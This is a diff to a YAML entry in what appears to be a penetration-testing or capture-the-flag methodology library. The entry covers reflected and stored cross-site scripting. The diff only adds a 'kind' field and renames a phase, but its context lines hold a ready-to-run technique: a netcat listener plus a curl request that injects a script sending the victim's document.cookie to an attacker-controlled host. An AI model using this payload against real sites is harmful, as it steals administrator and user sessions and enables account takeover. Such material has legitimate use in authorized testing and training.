@@ -1,5 +1,6 @@
 id: xss
 title: Cross-Site Scripting (XSS) & Cookie Stealing
+kind: service
 category: web
 description: Methodology for Reflected and Stored XSS. Covers payload execution verification, bypassing script filters, and capturing administrator session cookies with Netcat listener.
 triggers:
@@ -18,7 +19,7 @@ tags:
 techniques:
   - id: xss-cookie-stealer
     title: Session Cookie Exfiltration Payload
-    phase: exploitation
+    phase: foothold
     purpose: Inject JavaScript that sends the authenticated user or admin session cookies back to your Kali listener.
     commands:
       - cmd: nc -lvnp 8000 & curl -s -X POST -d "comment=<script>fetch('http://{{LHOST|10.10.14.2}}:8000/?c='+document.cookie)</script>" "{{TARGET_URL}}/comment.php"
